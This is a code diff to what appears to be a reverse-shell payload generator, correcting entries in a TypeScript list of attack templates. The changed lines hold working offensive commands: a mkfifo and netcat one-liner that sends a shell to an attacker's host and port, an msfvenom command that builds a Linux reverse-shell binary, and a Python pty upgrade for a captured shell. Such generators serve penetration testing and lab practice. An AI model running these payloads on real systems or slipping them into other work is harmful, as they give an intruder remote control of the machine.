@@ -40,7 +40,7 @@ export const PAYLOADS: Payload[] = [
     group: "reverse",
     label: "sh mkfifo",
     platform: "linux",
-    template: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bin/sh -i 2>&1|nc {{lhost}} {{lport}} >/tmp/f",
+    template: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {{lhost}} {{lport}} >/tmp/f",
     encodable: true,
   },
   {
@@ -182,7 +182,7 @@ export const PAYLOADS: Payload[] = [
     id: "mv-linux-elf",
     group: "msfvenom",
     label: "Linux elf",
-    platform: "windows",
+    platform: "linux",
     template: "msfvenom -p linux/x64/shell_reverse_tcp LHOST={{lhost}} LPORT={{lport}} -f elf -o shell.elf",
   },
   {
@@ -218,7 +218,7 @@ export const PAYLOADS: Payload[] = [
     group: "tty",
     label: "Python pty spawn",
     platform: "linux",
-    template: "# in reverse shell:\npython3 -c 'import pty;pty.spawn(\"/bin/bash/\")'\n# Ctrl+Z, then on kali:\nstty raw -echo; fg\n# then in shell:\nexport TERM=xterm; stty rows 38 columns 116",
+    template: "# in reverse shell:\npython3 -c 'import pty;pty.spawn(\"/bin/bash\")'\n# Ctrl+Z, then on kali:\nstty raw -echo; fg\n# then in shell:\nexport TERM=xterm; stty rows 38 columns 116",
   },
   {
     id: "tty-script",
